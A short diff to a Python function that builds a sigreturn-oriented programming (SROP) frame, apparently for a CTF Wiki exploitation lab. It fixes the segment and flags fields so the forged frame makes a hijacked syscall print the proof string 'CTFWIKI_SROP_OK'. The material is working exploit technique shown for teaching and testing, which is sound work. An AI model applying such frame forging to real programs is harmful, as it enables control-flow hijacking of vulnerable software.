@@ -18,6 +18,7 @@ def build_frame() -> bytes:
     def put64(offset: int, value: int) -> None:
         struct.pack_into("<Q", frame, offset, value)
 
+    put64(0, 0x6)                         # UC_SIGCONTEXT_SS | UC_STRICT_RESTORE_SS
     put64(104, 1)                         # RDI: STDOUT_FILENO
     put64(112, sym["proof_message"])      # RSI: fixed proof string
     put64(136, len(b"CTFWIKI_SROP_OK\n")) # RDX: write length
@@ -25,7 +26,7 @@ def build_frame() -> bytes:
     put64(160, sym["srop_scratch"])       # RSP: controlled return slot
     put64(168, sym["syscall_ret"])        # RIP: syscall; ret
     put64(176, 0x202)                     # EFLAGS
-    put64(184, 0x33)                      # user CS=0x33; reserved segment fields stay zero
+    put64(184, 0x002B000000000033)        # CS=0x33, GS=FS=0, SS=0x2b
     return bytes(frame)
 
 
